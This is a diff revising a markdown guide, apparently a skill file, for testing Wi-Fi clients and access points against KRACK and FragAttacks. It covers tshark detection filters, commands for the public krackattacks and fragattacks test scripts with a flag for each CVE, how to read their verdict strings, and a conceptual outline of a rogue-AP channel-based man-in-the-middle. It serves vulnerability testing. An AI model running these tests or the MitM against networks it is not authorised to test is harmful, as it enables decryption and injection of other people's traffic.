@@ -36,7 +36,7 @@ sudo tshark -i wlan0mon -Y 'wlan.fc.type_subtype==0x08' \
   -e wlan.rsn.capabilities.mfpc -e wlan.rsn.capabilities.mfpr \
   -e wlan.rsn.capabilities.ptksa_replay_counter
 # 802.11r (FT) present?  -> CVE-2017-13082 (the most reliable KRACK variant, no disconnect needed)
-sudo tshark -i wlan0mon -Y 'wlan.tag.number==55'        # Mobility Domain element = FT enabled
+sudo tshark -i wlan0mon -Y 'wlan.tag.number==54'        # Mobility Domain element (54) = FT enabled
 # TKIP negotiated?  -> GCMP/TKIP keystream-reuse decryption is far worse than CCMP (replay only)
 sudo tshark -i wlan0mon -Y 'wlan.rsn.pcs.type==2'       # 2 = TKIP
 ```
@@ -48,13 +48,22 @@ Reading it: **PMF required** does NOT stop KRACK/FragAttacks (it protects manage
 ```bash
 git clone https://github.com/vanhoefm/krackattacks-scripts
 cd krackattacks-scripts/krackattack
-sudo ./disable-hwcrypto.sh            # REQUIRED on some drivers so the test AP sees raw frames
-./krack-test-client.py                # all 4-way variants; connect target to printed SSID
-./krack-test-client.py --tptk         # install a temporary PTK first (variant that defeats some fixes)
-./krack-test-client.py --tptk-rand    # randomised TPTK variant
-./krack-test-client.py --group        # group-key handshake reinstallation (CVE-2017-13080/13081)
-./krack-test-client.py --gtkinit      # GTK reinstall during initial handshake
-./krack-ft-test.py                    # 802.11r Fast BSS Transition (CVE-2017-13082) — AP-side
+./build.sh && ./pysetup.sh            # patched hostapd + python venv (once)
+sudo ./disable-hwcrypto.sh            # software crypto, then reboot (undo: ./reenable-hwcrypto.sh)
+# every session: disable Wi-Fi in NetworkManager, then
+sudo rfkill unblock wifi
+sudo su                                # root shell, then inside it:
+source venv/bin/activate
+# set interface= in hostapd/hostapd.conf; the target client joins SSID "testnetwork" / PSK "abcdefgh" and must use DHCP
+./krack-test-client.py --replay-broadcast   # 1. accepts replayed broadcast frames?
+./krack-test-client.py --group --gtkinit    # 2. group-key handshake installs GTK with given RSC?
+./krack-test-client.py --group              # 3. GTK reinstall in group-key handshake (CVE-2017-13080)
+./krack-test-client.py                      # 4. PTK reinstall in 4-way handshake (CVE-2017-13077)
+./krack-test-client.py --tptk               # 5. same, after a forged M1 (temporary PTK variant)
+./krack-test-client.py --tptk-rand          # 6. same, forged M1 with random ANonce
+./krack-test-client.py --gtkinit            # 7. 4-way handshake installs GTK with given RSC?
+# AP side, 802.11r FT (CVE-2017-13082): wrap your own wpa_supplicant, then roam with wpa_cli
+./krack-ft-test.py wpa_supplicant -D nl80211 -i wlan0 -c network.conf   # network.conf uses key_mgmt=FT-PSK
 ```
 
 Verdict strings: `"IV reuse detected (IV=...)! Client is vulnerable to (part of) the KRACK attack"` or, worst case on `wpa_supplicant` 2.4–2.6 / Android 6, `"all-zero encryption key (TK) installed"` — the client reinstalled an **all-zero TK**, so traffic is decryptable with a known key. `"Client DOESN'T reinstall..."` = that handshake variant is patched (test the others before concluding patched).
@@ -67,39 +76,43 @@ Verdict strings: `"IV reuse detected (IV=...)! Client is vulnerable to (part of)
 ## 3. FragAttacks — fragmentation/aggregation test suite
 
 ```bash
-git clone https://github.com/vanhoefm/fragattacks
-cd fragattacks && ./build.sh                 # builds the patched hostap (needs libnl, openssl dev)
-sudo ./pyenv/bin/python fragattacks.py wlan0 ping    # SANITY: client must connect + get reply
+git clone https://github.com/vanhoefm/fragattacks.git fragattacks
+cd fragattacks/research && ./build.sh && ./pysetup.sh    # patched hostap + venv (once)
+# every session: disable Wi-Fi in NetworkManager, optionally ./droptraffic.sh, then
+sudo su                                # root shell, then inside it:
+source venv/bin/activate
+# Testing a CLIENT: add --ap (tool hosts SSID "testnetwork" / PSK "abcdefgh"; client must use DHCP).
+# Testing an AP: put its credentials in research/client.conf and omit --ap.
+# Mixed mode (one patched card) shown; injection mode adds --inject wlan1.
+./fragattack.py wlan0 --ap ping                    # SANITY: must print TEST COMPLETED SUCCESSFULLY
+./fragattack.py wlan0 --ap ping I,E,E              # SANITY: normal fragmented ping
+./fragattack.py wlan0 --ap ping-frag-sep           # fragments separated by another frame
 
-# --- design flaws (present even in correct implementations) ---
-sudo ... fragattacks.py wlan0 ping I,E,E              # baseline fragmented, encrypted
-sudo ... fragattacks.py wlan0 ping-frag-sep          # fragments sent in separate frames
-sudo ... fragattacks.py wlan0 mixed-key              # CVE-2020-24587 reassemble across rekey
-sudo ... fragattacks.py wlan0 cache-poison           # CVE-2020-24586 fragment cache not cleared
-sudo ... fragattacks.py wlan0 ping I,E,E --amsdu     # CVE-2020-24588 A-MSDU aggregation
-sudo ... fragattacks.py wlan0 amsdu-inject           # craft payload parsed as A-MSDU subframe
+# --- design flaws ---
+./fragattack.py wlan0 --ap ping I,E --amsdu        # accepts non-SPP A-MSDU (CVE-2020-24588)
+./fragattack.py wlan0 --ap amsdu-inject            # simulated A-MSDU injection (amsdu-inject-bad if parsing differs)
+./fragattack.py wlan0 --ap ping I,F,BE,AE          # mixed key (CVE-2020-24587); add --pn-per-qos if needed
+./fragattack.py wlan0 --ap ping I,E,R,AE           # fragment cache (CVE-2020-24586); --full-recon variant too
 
-# --- implementation flaws (test FIRST; most devastating & common on IoT/embedded) ---
-sudo ... fragattacks.py wlan0 ping I,P,P             # accept plaintext fragment? (26140/26143)
-sudo ... fragattacks.py wlan0 ping I,P --bcast-ra    # plaintext broadcast fragment (26145)
-sudo ... fragattacks.py wlan0 eapol-amsdu            # plaintext A-MSDU w/ RFC1042/EAPOL (26144)
-sudo ... fragattacks.py wlan0 eapol-inject           # forward EAPOL from unauthenticated (26139)
-sudo ... fragattacks.py wlan0 ping I,E,E,E --pn-per-qos  # non-consecutive PN reassembly (26146)
-
-# run AGAINST an AP instead of a client:
-sudo ... fragattacks.py wlan0 ping I,E,E --ap <AP-SSID>
+# --- implementation flaws (often the most practical) ---
+./fragattack.py wlan0 --ap ping I,E,E --inc-pn 2   # non-consecutive PNs (CVE-2020-26146)
+./fragattack.py wlan0 --ap ping I,E,P              # mixed plain/encrypted fragments (CVE-2020-26147)
+./fragattack.py wlan0 --ap ping I,P                # plaintext frame accepted (CVE-2020-26140/26143)
+./fragattack.py wlan0 --ap ping I,P,P              # plaintext fragments accepted
+./fragattack.py wlan0 --ap ping I,D,P --bcast-ra   # plaintext broadcast fragment (CVE-2020-26145)
+./fragattack.py wlan0 --ap eapol-amsdu I,P         # plaintext A-MSDU cloaked as EAPOL (CVE-2020-26144)
+./fragattack.py wlan0 eapol-inject 00:11:22:33:44:55   # AP forwards EAPOL before auth (CVE-2020-26139); tcpdump on 2nd device
 ```
 
-Verdict: `">>> FragAttack.received ping"` (or the test's success line) means the injection/reassembly path was accepted → **vulnerable** to that CVE. Record which test passed; each maps to a specific CVE row in `SKILL.md`.
+Verdict: `TEST COMPLETED SUCCESSFULLY` means the injection/reassembly path was accepted → **vulnerable** to that test's CVE; `Test timed out! Retry to be sure, or manually check result` means not shown vulnerable (retry cache tests several times). Tests marked "use tcpdump" in the upstream README are judged on the victim's own capture. Record which test passed; each maps to a specific CVE row in `SKILL.md`.
 
 ## 4. Channel-based MitM (the enabler for live exploitation)
 
 ```bash
-# Both families need a MitM that can withhold/delay/forward frames WITHOUT breaking encryption.
-# Clone the real AP on a DIFFERENT channel and lure the client with a CSA beacon:
-cd krackattacks-scripts/krackattack
-sudo ./krack-test-client.py            # the script builds the channel-based MitM internally
-# conceptual manual form (hostapd rogue on CH_B, real AP on CH_A, CSA to move the client):
+# Exploiting (not just testing) needs a MitM that can withhold/delay/forward frames WITHOUT breaking
+# encryption. The public test scripts do NOT build one: krack-test-client.py hosts its own AP and
+# fragattack.py connects/hosts directly. The channel-based MitM is described in the CCS 2017 paper.
+# Conceptual form (hostapd rogue on CH_B, real AP on CH_A, CSA to move the client):
 #   rogue AP: same SSID + BSSID, channel CH_B
 #   relay encrypted frames A<->B, choosing when to drop the client's handshake ACK so the AP
 #   retransmits message 3 -> client reinstalls PTK at the chosen moment.
